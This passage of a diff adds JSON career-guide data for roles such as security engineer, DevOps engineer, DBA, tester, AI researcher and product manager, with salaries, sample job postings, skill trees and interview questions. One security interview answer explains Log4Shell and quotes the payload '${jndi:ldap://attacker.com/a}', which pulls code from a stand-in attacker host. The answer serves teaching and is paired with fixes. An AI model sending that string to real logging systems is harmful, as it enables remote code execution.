+        "name": "可视化与工具",
+        "type": "core",
+        "children": [
+          {
+            "name": "Tableau/Power BI",
+            "type": "recommended",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "Excel数据透视表",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "机器学习基础",
+            "type": "optional",
+            "proficiency": "入门"
+          }
+        ]
+      }
+    ],
+    "skills": [
+      {
+        "name": "SQL",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "Python/Pandas",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "数据可视化",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "统计学",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "机器学习基础",
+        "importance": 3,
+        "courseId": null
+      }
+    ]
+  },
+  {
+    "id": "security",
+    "icon": "🔒",
+    "title": "安全工程师",
+    "desc": "负责系统安全防护、漏洞挖掘与渗透测试",
+    "salary": "20k-45k",
+    "demand": "高",
+    "learningPath": [
+      "计算机与网络基础",
+      "Web安全基础",
+      "渗透测试与工具",
+      "代码审计与逆向",
+      "内网渗透与提权",
+      "安全架构与合规"
+    ],
+    "requirements": [
+      {
+        "category": "tech",
+        "highlight": true,
+        "company": "奇安信",
+        "position": "渗透测试工程师",
+        "salary": "20k-40k·14薪",
+        "tags": [
+          "渗透测试",
+          "漏洞挖掘",
+          "红蓝对抗",
+          "CISP/OSCP"
+        ],
+        "desc": "负责客户系统安全评估与渗透测试，撰写安全报告"
+      },
+      {
+        "category": "tech",
+        "highlight": true,
+        "company": "阿里巴巴",
+        "position": "安全工程师",
+        "salary": "25k-50k·16薪",
+        "tags": [
+          "Web安全",
+          "代码审计",
+          "应急响应",
+          "SDL"
+        ],
+        "desc": "负责电商平台安全防护、漏洞修复与安全体系建设"
+      },
+      {
+        "category": "tech",
+        "highlight": false,
+        "company": "字节跳动",
+        "position": "安全研发工程师",
+        "salary": "30k-60k·15薪",
+        "tags": [
+          "安全工具开发",
+          "Python/Go",
+          "威胁检测",
+          "大数据安全"
+        ],
+        "desc": "负责安全检测系统和自动化安全工具平台开发"
+      },
+      {
+        "category": "soft",
+        "highlight": false,
+        "company": "腾讯",
+        "position": "安全合规工程师",
+        "salary": "25k-50k·16薪",
+        "tags": [
+          "等级保护",
+          "GDPR",
+          "数据安全法",
+          "安全审计"
+        ],
+        "desc": "负责腾讯云等产品的安全合规与数据隐私保护"
+      }
+    ],
+    "interviewQuestions": [
+      {
+        "category": "Web安全",
+        "difficulty": "medium",
+        "q": "SQL注入的原理和防御方法？",
+        "a": "攻击者通过拼接恶意SQL语句操作数据库。防御：参数化查询(预编译)、输入验证白名单、存储过程、最小权限原则、WAF拦截。严禁拼接SQL字符串。",
+        "link": "https://owasp.org/www-community/attacks/SQL_Injection"
+      },
+      {
+        "category": "漏洞原理",
+        "difficulty": "hard",
+        "q": "Log4j2漏洞(CVE-2021-44228)的原理？",
+        "a": "Log4j2的JNDI Lookup功能允许通过${}语法引用远程对象。攻击者构造${jndi:ldap://attacker.com/a}触发LDAP请求，远程加载恶意类执行代码。修复：升级版本、设置log4j2.formatMsgNoLookups=true。",
+        "link": "https://nvd.nist.gov/vuln/detail/CVE-2021-44228"
+      },
+      {
+        "category": "密码学",
+        "difficulty": "easy",
+        "q": "HTTPS的工作流程（SSL/TLS握手）？",
+        "a": "1.客户端发送支持的加密套件；2.服务器返回证书和公钥；3.客户端验证证书、生成对称密钥用公钥加密发送；4.服务器私钥解密；5.双方用对称密钥加密通信。",
+        "link": "https://www.cloudflare.com/learning/ssl/what-happens-in-a-tls-handshake/"
+      },
+      {
+        "category": "渗透测试",
+        "difficulty": "medium",
+        "q": "渗透测试的标准流程是什么？",
+        "a": "PTES标准：信息收集(域名/IP/子域名)→漏洞扫描→漏洞利用→权限提升→后渗透(内网横向移动)→痕迹清理→报告撰写。关键在信息收集越全面，后续成功率越高。",
+        "link": "http://www.pentest-standard.org/"
+      }
+    ],
+    "skillTree": [
+      {
+        "name": "基础能力",
+        "type": "core",
+        "children": [
+          {
+            "name": "网络协议(TCP/IP/HTTP)",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "Linux系统管理",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "Python脚本开发",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "数据库基础",
+            "type": "recommended",
+            "proficiency": "熟练"
+          }
+        ]
+      },
+      {
+        "name": "安全攻防",
+        "type": "core",
+        "children": [
+          {
+            "name": "Web安全(OWASP Top10)",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "渗透测试工具链",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "代码审计",
+            "type": "recommended",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "逆向分析",
+            "type": "optional",
+            "proficiency": "入门"
+          }
+        ]
+      },
+      {
+        "name": "安全体系",
+        "type": "core",
+        "children": [
+          {
+            "name": "SDL安全开发流程",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "应急响应与取证",
+            "type": "recommended",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "安全合规(等保/GDPR)",
+            "type": "recommended",
+            "proficiency": "入门"
+          }
+        ]
+      }
+    ],
+    "skills": [
+      {
+        "name": "Web安全(OWASP)",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "渗透测试",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "密码学",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "Python/C",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "网络协议分析",
+        "importance": 4,
+        "courseId": null
+      }
+    ]
+  },
+  {
+    "id": "devops",
+    "icon": "🔄",
+    "title": "DevOps/SRE工程师",
+    "desc": "负责CI/CD流水线、容器化与运维自动化",
+    "salary": "20k-45k",
+    "demand": "高",
+    "learningPath": [
+      "Linux系统管理",
+      "Docker容器化",
+      "Kubernetes编排",
+      "CI/CD流水线",
+      "监控与日志",
+      "IaC与自动化"
+    ],
+    "requirements": [
+      {
+        "category": "tech",
+        "highlight": true,
+        "company": "字节跳动",
+        "position": "SRE工程师",
+        "salary": "30k-60k·15薪",
+        "tags": [
+          "K8s精通",
+          "Go/Python",
+          "高可用架构",
+          "故障自愈"
+        ],
+        "desc": "负责抖音/TikTok全球服务稳定性和自动化运维"
+      },
+      {
+        "category": "tech",
+        "highlight": true,
+        "company": "阿里巴巴",
+        "position": "运维开发工程师",
+        "salary": "25k-50k·16薪",
+        "tags": [
+          "Docker/K8s",
+          "CI/CD",
+          "自动化运维",
+          "Linux内核"
+        ],
+        "desc": "负责阿里云基础设施运维和自动化平台开发"
+      },
+      {
+        "category": "tech",
+        "highlight": false,
+        "company": "腾讯",
+        "position": "DevOps工程师",
+        "salary": "25k-50k·16薪",
+        "tags": [
+          "CICD",
+          "容器化",
+          "监控体系",
+          "Python/Go"
+        ],
+        "desc": "负责腾讯云产品的持续交付流水线和运效提升"
+      },
+      {
+        "category": "tech",
+        "highlight": false,
+        "company": "美团",
+        "position": "基础架构SRE",
+        "salary": "30k-60k·15薪",
+        "tags": [
+          "K8s运维",
+          "服务网格",
+          "混沌工程",
+          "5年以上"
+        ],
+        "desc": "负责美团基础架构和高并发服务稳定性保障"
+      }
+    ],
+    "interviewQuestions": [
+      {
+        "category": "Docker",
+        "difficulty": "easy",
+        "q": "Docker镜像分层原理？如何减小镜像体积？",
+        "a": "Docker镜像由多层只读层组成，每层对应Dockerfile一条指令。减小体积：多阶段构建、alpine基础镜像、.dockerignore、合并RUN指令。",
+        "link": "https://docs.docker.com/build/building/multi-stage/"
+      },
+      {
+        "category": "K8s",
+        "difficulty": "medium",
+        "q": "Kubernetes的Service类型有哪些？",
+        "a": "ClusterIP(集群内部访问)、NodePort(节点端口映射)、LoadBalancer(云负载均衡)、ExternalName(DNS别名)。生产环境常用LoadBalancer+Ingress组合。",
+        "link": "https://kubernetes.io/docs/concepts/services-networking/service/"
+      },
+      {
+        "category": "CI/CD",
+        "difficulty": "medium",
+        "q": "蓝绿部署和金丝雀发布有什么区别？",
+        "a": "蓝绿：两套环境切换，流量瞬间切换，回滚快但资源翻倍；金丝雀：逐步放量(5%→25%→100%)，观察指标逐步切换，能发现小范围问题。",
+        "link": "https://martinfowler.com/bliki/BlueGreenDeployment.html"
+      },
+      {
+        "category": "Linux",
+        "difficulty": "hard",
+        "q": "Linux中进程的虚拟内存空间布局？",
+        "a": "用户空间：代码段(.text)、数据段(.data/.bss)、堆(向上增长)、内存映射区、栈(向下增长)。内核空间高地址。mm_struct管理进程虚拟内存，页表映射到物理地址。",
+        "link": "https://www.kernel.org/doc/html/latest/admin-guide/mm/concepts.html"
+      }
+    ],
+    "skillTree": [
+      {
+        "name": "容器与编排",
+        "type": "core",
+        "children": [
+          {
+            "name": "Docker",
+            "type": "core",
+            "children": [
+              {
+                "name": "Dockerfile与镜像管理",
+                "type": "core",
+                "proficiency": "精通"
+              },
+              {
+                "name": "docker-compose编排",
+                "type": "core",
+                "proficiency": "熟练"
+              }
+            ]
+          },
+          {
+            "name": "Kubernetes",
+            "type": "core",
+            "children": [
+              {
+                "name": "核心资源(Pod/Service/Deploy)",
+                "type": "core",
+                "proficiency": "熟练"
+              },
+              {
+                "name": "Helm包管理",
+                "type": "recommended",
+                "proficiency": "入门"
+              },
+              {
+                "name": "服务网格(Istio)",
+                "type": "optional",
+                "proficiency": "入门"
+              }
+            ]
+          }
+        ]
+      },
+      {
+        "name": "自动化",
+        "type": "core",
+        "children": [
+          {
+            "name": "CI/CD(Jenkins/GitLab CI)",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "Ansible/Terraform",
+            "type": "recommended",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "Shell/Python脚本",
+            "type": "core",
+            "proficiency": "精通"
+          }
+        ]
+      },
+      {
+        "name": "可观测性",
+        "type": "core",
+        "children": [
+          {
+            "name": "Prometheus+Grafana",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "ELK日志系统",
+            "type": "recommended",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "分布式链路追踪",
+            "type": "recommended",
+            "proficiency": "入门"
+          }
+        ]
+      }
+    ],
+    "skills": [
+      {
+        "name": "Docker/K8s",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "CI/CD(Jenkins/GitLab)",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "Linux运维",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "Prometheus/Grafana",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "Terraform/Ansible",
+        "importance": 3,
+        "courseId": null
+      }
+    ]
+  },
+  {
+    "id": "dba",
+    "icon": "💾",
+    "title": "数据库管理员(DBA)",
+    "desc": "管理数据库系统的性能优化与备份恢复",
+    "salary": "15k-35k",
+    "demand": "中",
+    "learningPath": [
+      "SQL基础与进阶",
+      "MySQL深入",
+      "主从复制与高可用",
+      "备份恢复策略",
+      "性能调优",
+      "多数据库与云"
+    ],
+    "requirements": [
+      {
+        "category": "tech",
+        "highlight": true,
+        "company": "阿里巴巴",
+        "position": "数据库管理员(DBA)",
+        "salary": "20k-45k·16薪",
+        "tags": [
+          "MySQL精通",
+          "性能调优",
+          "高可用",
+          "Oracle加分"
+        ],
+        "desc": "负责淘宝/天猫核心交易数据库的稳定性与性能优化"
+      },
+      {
+        "category": "tech",
+        "highlight": false,
+        "company": "腾讯",
+        "position": "数据库运维工程师",
+        "salary": "20k-40k·16薪",
+        "tags": [
+          "MySQL/Redis",
+          "自动化运维",
+          "SQL优化",
+          "Python"
+        ],
+        "desc": "负责腾讯云数据库产品的日常运维与自动化平台建设"
+      },
+      {
+        "category": "tech",
+        "highlight": false,
+        "company": "字节跳动",
+        "position": "数据库SRE",
+        "salary": "30k-60k·15薪",
+        "tags": [
+          "大规模MySQL",
+          "分布式数据库",
+          "内核开发",
+          "Go/Python"
+        ],
+        "desc": "负责抖音海量数据存储的高可用架构与自动化管理"
+      },
+      {
+        "category": "bonus",
+        "highlight": false,
+        "company": "美团",
+        "position": "DBA(NewSQL方向)",
+        "salary": "25k-50k·15薪",
+        "tags": [
+          "TiDB",
+          "分布式",
+          "云原生数据库",
+          "内核经验"
+        ],
+        "desc": "负责分布式NewSQL数据库(TiDB)的落地与运维"
+      }
+    ],
+    "interviewQuestions": [
+      {
+        "category": "MySQL",
+        "difficulty": "medium",
+        "q": "InnoDB的MVCC(多版本并发控制)是怎么实现的？",
+        "a": "通过UNDO日志保留行的历史版本，每行有DB_TRX_ID(事务ID)和DB_ROLL_PTR(回滚指针)。ReadView机制判断可见性：READ COMMITTED每次语句生成ReadView，REPEATABLE READ每次事务生成。",
+        "link": "https://dev.mysql.com/doc/refman/8.0/en/innodb-multi-versioning.html"
+      },
+      {
+        "category": "索引",
+        "difficulty": "medium",
+        "q": "MySQL中索引失效的常见场景？",
+        "a": "1.复合索引不满足最左前缀；2.WHERE子句对索引列使用函数/计算；3.LIKE以%开头；4.OR条件中有非索引列；5.隐式类型转换(字符串不加引号)；6.!=/<>比较。",
+        "link": "https://dev.mysql.com/doc/refman/8.0/en/optimization-indexes.html"
+      },
+      {
+        "category": "备份",
+        "difficulty": "easy",
+        "q": "mysqldump和xtrabackup的区别？",
+        "a": "mysqldump是逻辑备份(SQL文本)，可跨版本恢复，但大库备份慢且锁表；XtraBackup是物理备份(数据文件)，备份恢复快、不锁表(基于Redo Log)，适合大型生产库。",
+        "link": "https://docs.percona.com/percona-xtrabackup/8.0/"
+      },
+      {
+        "category": "高可用",
+        "difficulty": "hard",
+        "q": "MySQL主从复制延迟的原因和解决方案？",
+        "a": "原因：从库硬件差、网络延迟、大事务、从库单线程(SQL Thread)。方案：并行复制(5.7+的LOGICAL_CLOCK)、读写分离中间件自动路由、升级从库硬件、拆分大事务。",
+        "link": "https://dev.mysql.com/doc/refman/8.0/en/replication.html"
+      }
+    ],
+    "skillTree": [
+      {
+        "name": "数据库核心",
+        "type": "core",
+        "children": [
+          {
+            "name": "MySQL",
+            "type": "core",
+            "children": [
+              {
+                "name": "InnoDB存储引擎",
+                "type": "core",
+                "proficiency": "精通"
+              },
+              {
+                "name": "索引优化与SQL调优",
+                "type": "core",
+                "proficiency": "精通"
+              },
+              {
+                "name": "事务与锁机制",
+                "type": "core",
+                "proficiency": "熟练"
+              },
+              {
+                "name": "主从复制与高可用",
+                "type": "core",
+                "proficiency": "熟练"
+              }
+            ]
+          },
+          {
+            "name": "PostgreSQL",
+            "type": "recommended",
+            "children": [
+              {
+                "name": "WAL日志与流复制",
+                "type": "recommended",
+                "proficiency": "入门"
+              }
+            ]
+          }
+        ]
+      },
+      {
+        "name": "运维能力",
+        "type": "core",
+        "children": [
+          {
+            "name": "备份恢复策略",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "监控与告警(PMM/Zabbix)",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "自动化运维脚本",
+            "type": "recommended",
+            "proficiency": "熟练"
+          }
+        ]
+      },
+      {
+        "name": "扩展技术",
+        "type": "recommended",
+        "children": [
+          {
+            "name": "Redis运维",
+            "type": "recommended",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "云数据库(RDS/云原生)",
+            "type": "recommended",
+            "proficiency": "入门"
+          },
+          {
+            "name": "NewSQL(TiDB/CockroachDB)",
+            "type": "optional",
+            "proficiency": "入门"
+          }
+        ]
+      }
+    ],
+    "skills": [
+      {
+        "name": "MySQL",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "SQL优化",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "备份恢复",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "Redis运维",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "PostgreSQL",
+        "importance": 3,
+        "courseId": null
+      }
+    ]
+  },
+  {
+    "id": "testing",
+    "icon": "🧪",
+    "title": "软件测试工程师",
+    "desc": "设计测试用例，保障软件质量与自动化测试",
+    "salary": "12k-25k",
+    "demand": "高",
+    "learningPath": [
+      "测试理论基础",
+      "编程语言基础",
+      "自动化测试框架",
+      "接口与性能测试",
+      "CI/CD与测试平台",
+      "测试架构与专项"
+    ],
+    "requirements": [
+      {
+        "category": "tech",
+        "highlight": true,
+        "company": "字节跳动",
+        "position": "测试开发工程师",
+        "salary": "20k-40k·15薪",
+        "tags": [
+          "自动化测试",
+          "Python/Java",
+          "CI/CD",
+          "测试工具开发"
+        ],
+        "desc": "负责抖音产品质量保障和自动化测试平台建设"
+      },
+      {
+        "category": "tech",
+        "highlight": true,
+        "company": "腾讯",
+        "position": "质量工程师(QA)",
+        "salary": "15k-30k·16薪",
+        "tags": [
+          "测试用例设计",
+          "接口测试",
+          "性能测试",
+          "Linux"
+        ],
+        "desc": "负责微信/QQ核心功能测试和质量管理"
+      },
+      {
+        "category": "tech",
+        "highlight": false,
+        "company": "美团",
+        "position": "测试开发专家",
+        "salary": "25k-50k·15薪",
+        "tags": [
+          "测试架构",
+          "自动化框架",
+          "性能压测",
+          "5年以上"
+        ],
+        "desc": "负责美团全链路质量保障和测试效能提升"
+      },
+      {
+        "category": "bonus",
+        "highlight": false,
+        "company": "蚂蚁集团",
+        "position": "高级测试开发",
+        "salary": "25k-50k·16薪",
+        "tags": [
+          "全栈测试",
+          "安全测试",
+          "混沌工程",
+          "测试左移"
+        ],
+        "desc": "负责支付系统质量保障，从需求到上线全流程质量管理"
+      }
+    ],
+    "interviewQuestions": [
+      {
+        "category": "测试方法",
+        "difficulty": "easy",
+        "q": "黑盒测试和白盒测试的区别？",
+        "a": "黑盒测试关注功能是否符合需求规格，不关心内部实现，如等价类、边界值测试；白盒测试基于代码逻辑，检查内部结构，如语句覆盖、分支覆盖、路径覆盖。",
+        "link": "https://www.istqb.org/"
+      },
+      {
+        "category": "自动化",
+        "difficulty": "medium",
+        "q": "Selenium中隐式等待和显式等待的区别？",
+        "a": "隐式等待(implicitly_wait)全局设置等待时间，对每个元素查找生效；显式等待(WebDriverWait+EC)针对特定条件等待，灵活且精准(如等待元素可点击)。推荐显式等待。",
+        "link": "https://www.selenium.dev/documentation/webdriver/waits/"
+      },
+      {
+        "category": "接口测试",
+        "difficulty": "medium",
+        "q": "HTTP的GET和POST请求有什么区别？",
+        "a": "GET参数在URL中(有长度限制、明文)、幂等可缓存；POST参数在请求体中(无长度限制、更安全)、非幂等。RESTful中GET用于查询，POST用于创建资源。",
+        "link": "https://developer.mozilla.org/zh-CN/docs/Web/HTTP/Methods"
+      },
+      {
+        "category": "性能测试",
+        "difficulty": "hard",
+        "q": "如何设计一个合理的性能测试方案？",
+        "a": "1.确定性能指标(TPS/RT/并发数)；2.分析业务场景(核心交易链路)；3.设计测试模型(阶梯加压)；4.执行压测(JMeter分布式)；5.监控服务器指标(CPU/内存/磁盘IO)；6.分析瓶颈(SQL慢查询/线程池)；7.调优后回归验证。",
+        "link": "https://jmeter.apache.org/"
+      }
+    ],
+    "skillTree": [
+      {
+        "name": "测试基础",
+        "type": "core",
+        "children": [
+          {
+            "name": "测试用例设计方法",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "缺陷管理与流程",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "需求分析与评审",
+            "type": "core",
+            "proficiency": "熟练"
+          }
+        ]
+      },
+      {
+        "name": "自动化测试",
+        "type": "core",
+        "children": [
+          {
+            "name": "Selenium/Appium",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "Pytest/TestNG框架",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "接口自动化(Postman/Requests)",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "CI/CD测试集成",
+            "type": "recommended",
+            "proficiency": "入门"
+          }
+        ]
+      },
+      {
+        "name": "专项测试",
+        "type": "recommended",
+        "children": [
+          {
+            "name": "性能测试(JMeter/Locust)",
+            "type": "recommended",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "安全测试基础",
+            "type": "optional",
+            "proficiency": "入门"
+          },
+          {
+            "name": "测试工具开发(Python)",
+            "type": "recommended",
+            "proficiency": "熟练"
+          }
+        ]
+      }
+    ],
+    "skills": [
+      {
+        "name": "Python/Java",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "Selenium/Appium",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "JMeter性能测试",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "测试用例设计",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "CI/CD集成",
+        "importance": 3,
+        "courseId": null
+      }
+    ]
+  },
+  {
+    "id": "ai",
+    "icon": "🤖",
+    "title": "AI大模型研究员",
+    "desc": "研究LLM训练与微调，推动AGI前沿探索",
+    "salary": "40k-100k",
+    "demand": "极高",
+    "learningPath": [
+      "数学基础",
+      "深度学习基础",
+      "NLP专项",
+      "大模型训练",
+      "模型部署与优化",
+      "前沿研究方向"
+    ],
+    "requirements": [
+      {
+        "category": "tech",
+        "highlight": true,
+        "company": "深度求索(DeepSeek)",
+        "position": "大模型研究员",
+        "salary": "50k-100k·14薪",
+        "tags": [
+          "LLM训练",
+          "RLHF",
+          "分布式训练",
+          "顶会论文"
+        ],
+        "desc": "参与通用人工智能(AGI)前沿研究和大模型训练优化"
+      },
+      {
+        "category": "tech",
+        "highlight": true,
+        "company": "字节跳动",
+        "position": "AI算法研究员(大模型)",
+        "salary": "45k-90k·15薪",
+        "tags": [
+          "LLM微调",
+          "多模态",
+          "Agent",
+          "博士优先"
+        ],
+        "desc": "负责豆包大模型研发和多模态大模型前沿探索"
+      },
+      {
+        "category": "tech",
+        "highlight": false,
+        "company": "百度",
+        "position": "NLP大模型研究员",
+        "salary": "40k-80k·16薪",
+        "tags": [
+          "预训练",
+          "SFT",
+          "模型评估",
+          "ACL/EMNLP"
+        ],
+        "desc": "参与文心一言大模型训练优化与算法创新"
+      },
+      {
+        "category": "tech",
+        "highlight": false,
+        "company": "阿里云",
+        "position": "通义大模型研究员",
+        "salary": "45k-90k·16薪",
+        "tags": [
+          "MoE架构",
+          "长上下文",
+          "代码大模型",
+          "开源"
+        ],
+        "desc": "负责通义千问系列大模型研发与开源生态建设"
+      }
+    ],
+    "interviewQuestions": [
+      {
+        "category": "Transformer",
+        "difficulty": "hard",
+        "q": "Transformer中Multi-Head Attention的计算过程？为什么用多头？",
+        "a": "输入X投影得到Q/K/V，每个头计算Attention(QK^T/√d_k)·V。多头让模型关注不同表示子空间(局部/全局依赖)，最后Concat多头的输出并线性变换。head=8是常见配置。",
+        "link": "https://arxiv.org/abs/1706.03762"
+      },
+      {
+        "category": "LLM训练",
+        "difficulty": "hard",
+        "q": "RLHF(RL from Human Feedback)的训练流程？",
+        "a": "三步：1.SFT有监督微调基座模型；2.训练奖励模型(RM)通过人类偏好排序数据；3.PPO强化学习用RM奖励信号优化策略模型。核心是把人类偏好转化为可优化的奖励信号。",
+        "link": "https://arxiv.org/abs/2203.02155"
+      },
+      {
+        "category": "推理优化",
+        "difficulty": "medium",
+        "q": "大模型量化(GPTQ/AWQ)的基本原理？",
+        "a": "将FP16权重降低到4-bit/8-bit降低内存。GPTQ逐列量化+权重矫正，AWQ基于激活值分布保护重要权重通道。INT4量化可使70B模型在单A100运行。",
+        "link": "https://arxiv.org/abs/2306.00978"
+      },
+      {
+        "category": "RAG",
+        "difficulty": "medium",
+        "q": "RAG(检索增强生成)的工作流程和关键组件？",
+        "a": "1.将知识库文档切片为chunk→Embedding向量化→存入向量数据库(Pinecone/Milvus)；2.用户Query向量化→相似度检索Top-K chunk；3.将检索内容+Query拼接为Prompt送给LLM生成答案。关键是chunk策略和Embedding模型选择。",
+        "link": "https://arxiv.org/abs/2005.11401"
+      }
+    ],
+    "skillTree": [
+      {
+        "name": "数学与基础",
+        "type": "core",
+        "children": [
+          {
+            "name": "线性代数/概率论",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "深度学习(CNN/RNN/Transformer)",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "Python/PyTorch",
+            "type": "core",
+            "proficiency": "精通"
+          }
+        ]
+      },
+      {
+        "name": "大模型技术",
+        "type": "core",
+        "children": [
+          {
+            "name": "Transformer与Attention",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "预训练与微调(SFT/LoRA)",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "RLHF与对齐技术",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "分布式训练(FSDP/DeepSpeed)",
+            "type": "recommended",
+            "proficiency": "熟练"
+          }
+        ]
+      },
+      {
+        "name": "应用与前沿",
+        "type": "core",
+        "children": [
+          {
+            "name": "RAG与向量检索",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "模型量化与推理加速",
+            "type": "recommended",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "多模态大模型",
+            "type": "optional",
+            "proficiency": "入门"
+          },
+          {
+            "name": "AI Agent智能体",
+            "type": "optional",
+            "proficiency": "入门"
+          }
+        ]
+      }
+    ],
+    "skills": [
+      {
+        "name": "Python/PyTorch",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "Transformer架构",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "LLM训练/微调",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "数学(线代/概率)",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "GPU/CUDA编程",
+        "importance": 4,
+        "courseId": null
+      }
+    ]
+  },
+  {
+    "id": "product",
+    "icon": "📋",
+    "title": "产品经理",
+    "desc": "负责需求分析、产品规划与项目推进",
+    "salary": "15k-40k",
+    "demand": "高",
+    "learningPath": [
+      "产品基础认知",
+      "需求分析能力",
+      "产品设计工具",
+      "数据分析驱动",
+      "商业化思维",
+      "AI产品思维"
+    ],
+    "requirements": [
+      {
+        "category": "tech",
+        "highlight": true,
+        "company": "字节跳动",
+        "position": "产品经理(抖音)",
+        "salary": "25k-55k·15薪",
+        "tags": [
+          "用户增长",
+          "数据分析",
+          "AB测试",
+          "3年以上"
+        ],
+        "desc": "负责抖音核心功能产品设计与用户增长策略"
+      },
+      {
+        "category": "tech",
+        "highlight": true,
+        "company": "腾讯",
+        "position": "产品策划(微信)",
+        "salary": "20k-45k·16薪",
+        "tags": [
+          "社交产品",
+          "用户体验",
+          "需求分析",
+          "项目管理"
+        ],
+        "desc": "参与微信生态产品功能策划与迭代"
+      },
+      {
+        "category": "tech",
+        "highlight": false,
+        "company": "美团",
+        "position": "高级产品经理",
+        "salary": "25k-55k·15薪",
+        "tags": [
+          "O2O产品",
+          "商业化",
+          "策略产品",
+          "5年以上"
+        ],
+        "desc": "负责美团外卖/到店业务产品策略和商业化设计"
+      },
+      {
+        "category": "bonus",
+        "highlight": false,
+        "company": "小米",
+        "position": "AI产品经理",
+        "salary": "30k-60k·14薪",
+        "tags": [
+          "AI/LLM经验",
+          "智能硬件",
+          "IoT产品",
+          "创新思维"
+        ],
+        "desc": "负责小爱同学及AIoT智能产品规划与体验设计"
+      }
+    ],
+    "interviewQuestions": [
+      {
+        "category": "产品思维",
+        "difficulty": "medium",
+        "q": "如何判断一个需求的优先级？",
+        "a": "使用RICE模型：Reach(影响用户数)×Impact(影响程度)×Confidence(信心)/Effort(工作量)。也可用Kano模型区分基本型/期望型/兴奋型需求。优先做高ROI、符合OKR的需求。",
+        "link": "https://www.productplan.com/glossary/rice-scoring-model/"
+      },
+      {
+        "category": "数据分析",
+        "difficulty": "medium",
+        "q": "如果某个功能的数据下降了30%，你的排查思路？",
+        "a": "1.确认时间节点和影响范围(是否版本发布导致)；2.拆解维度：用户群/地域/设备/渠道；3.检查埋点是否异常；4.查看用户反馈和竞品动态；5.通过AB回滚验证假设。",
+        "link": ""
+      },
+      {
+        "category": "项目推动",
+        "difficulty": "easy",
+        "q": "开发说你的需求做不了怎么办？",
+        "a": "1.了解技术限制的具体原因；2.共同探讨替代方案或降级方案；3.引入技术负责人一起评估可行性；4.如确实不可行，调整需求方案并重新排期。核心是沟通而非对抗。",
+        "link": ""
+      },
+      {
+        "category": "商业思维",
+        "difficulty": "hard",
+        "q": "如何为一个SaaS产品制定定价策略？",
+        "a": "1.竞品价格调研(价格锚定)；2.价值定价：基于客户使用产生的ROI倒推；3.分层定价(免费版/专业版/企业版)；4.考虑LTV/CAC>3的可持续性；5.A/B测试不同价格点的转化率和流失率。",
+        "link": ""
+      }
+    ],
+    "skillTree": [
+      {
+        "name": "产品基础",
+        "type": "core",
+        "children": [
+          {
+            "name": "需求分析与PRD撰写",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "原型设计(Figma/Axure)",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "用户研究与调研",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "竞品分析",
+            "type": "core",
+            "proficiency": "精通"
+          }
+        ]
+      },
+      {
+        "name": "数据与增长",
+        "type": "core",
+        "children": [
+          {
+            "name": "SQL与数据分析",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "埋点设计与数据看板",
+            "type": "recommended",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "AB测试与增长模型",
+            "type": "recommended",
+            "proficiency": "熟练"
+          }
+        ]
+      },
+      {
+        "name": "软技能",
+        "type": "core",
+        "children": [
+          {
+            "name": "项目管理(Scrum/看板)",
